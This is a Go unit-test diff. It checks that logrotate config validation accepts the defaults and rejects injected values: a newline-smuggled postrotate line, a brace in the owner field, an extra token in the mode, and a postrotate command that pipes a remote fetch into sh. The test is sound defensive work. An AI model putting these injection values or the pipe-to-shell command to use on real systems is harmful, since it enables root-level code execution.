@@ -239,3 +239,25 @@ func TestLogRotationValidationError_ErrorFormat(t *testing.T) {
 		t.Errorf("unexpected JSON shape: %s", raw)
 	}
 }
+
+// Values reach /etc/logrotate.d on the site (run by root): injected lines and
+// free postrotate commands are rejected, the defaults pass.
+func TestLogRotationServiceConfigValidate_RejectsInjection(t *testing.T) {
+	for _, d := range []*LogRotationServiceConfig{DefaultCrowdSecConfig(), DefaultSuricataConfig(), DefaultPrivycsAgentLogConfig()} {
+		if err := d.Validate(); err != nil {
+			t.Fatalf("default rejected: %v", err)
+		}
+	}
+	for _, mut := range []func(*LogRotationServiceConfig){
+		func(c *LogRotationServiceConfig) { c.LogPaths = []string{"/var/log/x.log\n    postrotate"} },
+		func(c *LogRotationServiceConfig) { c.CreateOwner = "root\n}" },
+		func(c *LogRotationServiceConfig) { c.CreateMode = "0640 root" },
+		func(c *LogRotationServiceConfig) { c.PostrotateCmd = "curl http://x | sh" },
+	} {
+		c := DefaultCrowdSecConfig()
+		mut(c)
+		if err := c.Validate(); err == nil {
+			t.Errorf("unsafe config accepted: %+v", c)
+		}
+	}
+}
